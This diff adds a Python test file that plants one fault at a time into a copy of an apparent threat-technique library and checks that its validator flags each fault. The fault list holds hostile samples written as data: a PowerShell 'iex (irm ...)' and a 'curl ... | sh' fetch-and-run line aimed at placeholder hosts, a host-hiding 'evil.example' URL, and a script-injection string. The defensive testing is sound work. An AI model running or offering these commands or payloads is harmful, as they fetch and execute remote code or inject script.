@@ -1,0 +1,104 @@
+"""Plant one fault at a time in a copy of the library and see that the check names it."""
+import pathlib
+import shutil
+import subprocess
+import sys
+import tempfile
+import unittest
+
+ROOT = pathlib.Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT))
+import build  # noqa: E402
+import library  # noqa: E402
+
+TARGET = "readme-paste-command.yaml"
+LINE = "report_to:\n- "
+FAULTS = {
+    "live address": ("[live address]", LINE, LINE + "See https://bad.example.com/x now. "),
+    "bare host": ("[live address]", LINE, LINE + "See bad-host.cc now. "),
+    "link to a host not on the list": ("[live address]", "url: https://www.jamf.com/", "url: https://evil.example/"),
+    "link that hides its host": ("[schema]", "url: https://www.jamf.com/", "url: https://evil.example\\@www.jamf.com/"),
+    "raw command": ("[command]", LINE, LINE + "Paste iex (irm bad[.]cc/a) here. "),
+    "piped command": ("[command]", LINE, LINE + "curl -s bad[.]cc | sh "),
+    "install command": ("[command]", LINE, LINE + "pip install something "),
+    "unknown related id": ("[related]", "related:\n", "related:\n- no-such-entry\n"),
+    "e-mail": ("[e-mail]", LINE, LINE + "Write to someone@users.example.com "),
+    "wallet": ("[wallet]", LINE, LINE + "0x52908400098527886E0F7030069857D2E4169EE7 "),
+    "account handle": ("[name]", LINE, LINE + "Run by @some-user "),
+    "repository name": ("[name]", LINE, LINE + "See some-user/free-tool "),
+    "value outside a closed list": ("[schema]", "evidence_level: followed", "evidence_level: certain"),
+    "unknown field": ("[schema]", "status: draft", "status: draft\nextra: x"),
+    "key twice": ("[yaml]", "status: draft", "status: draft\nstatus: draft"),
+    "id used twice": ("[id]", "id: readme-paste-command", "id: star-bursts"),
+    "unknown case": ("[case link]", "case: encrypted-powershell-kit", "case: no-such-case"),
+    "word not used here": ("[wording]", LINE, LINE + "A novel trick. "),
+    "long dash": ("[wording]", LINE, LINE + "One \u2014 two "),
+}
+
+
+class Faults(unittest.TestCase):
+    def check(self, root, *more):
+        return subprocess.run([sys.executable, str(ROOT / "check.py"), "--root", str(root), *more],
+                              capture_output=True, text=True)
+
+    def copy(self, tmp):
+        root = pathlib.Path(tmp) / "copy"
+        shutil.copytree(ROOT, root, ignore=shutil.ignore_patterns(".git", "internal", "__pycache__"))
+        return root
+
+    def test_clean_copy_passes(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            result = self.check(self.copy(tmp))
+            self.assertEqual(result.returncode, 0, result.stdout + result.stderr)
+
+    def test_each_fault_is_named(self):
+        for label, (tag, old, new) in FAULTS.items():
+            with self.subTest(label), tempfile.TemporaryDirectory() as tmp:
+                root = self.copy(tmp)
+                path = root / "techniques" / TARGET
+                text = path.read_text(encoding="utf-8")
+                self.assertIn(old, text)
+                path.write_text(text.replace(old, new, 1), encoding="utf-8")
+                result = self.check(root, "--skip-site")
+                self.assertEqual(result.returncode, 1, result.stdout + result.stderr)
+                self.assertIn(tag, result.stdout)
+
+    def test_missing_case_file_and_listed_account(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root, cases = self.copy(tmp), pathlib.Path(tmp) / "cases-repo"
+            for case in library.load(root)[0]["cases"]:
+                (cases / "cases" / case).mkdir(parents=True)
+                (cases / "cases" / case / "index.md").write_text("x")
+            (cases / "CHANGELOG.md").write_text("x")
+            (cases / "METHOD.md").write_text("x")
+            rows = "type,value\nurl,https://github.com/plainname/thing\n"
+            (cases / "cases" / "weex-mcp-unclaimed-name" / "indicators.csv").write_text(rows)
+            self.assertEqual(self.check(root, "--cases", str(cases), "--skip-site").returncode, 0)
+            path = root / "techniques" / TARGET
+            path.write_text(path.read_text(encoding="utf-8").replace(LINE, LINE + "Owned by plainname. ", 1), encoding="utf-8")
+            (cases / "cases" / "encrypted-powershell-kit" / "index.md").unlink()
+            result = self.check(root, "--cases", str(cases), "--skip-site")
+            self.assertEqual(result.returncode, 1)
+            self.assertIn("[name]", result.stdout)
+            self.assertIn("[case link]", result.stdout)
+
+    def test_stale_site_is_named(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = self.copy(tmp)
+            (root / "docs" / "about.html").write_text("old")
+            self.assertIn("[site]", self.check(root).stdout)
+
+    def test_text_from_entries_is_escaped(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = self.copy(tmp)
+            path = root / "techniques" / TARGET
+            path.write_text(path.read_text(encoding="utf-8").replace(
+                LINE, LINE + "'<script>alert(1)</script>\" onclick=\"x'\n- ", 1), encoding="utf-8")
+            for name, data in build.render(root).items():
+                if name.endswith(".html"):
+                    self.assertNotIn("<script>alert", data.decode())
+                    self.assertNotIn('" onclick="', data.decode())
+
+
+if __name__ == "__main__":
+    unittest.main()
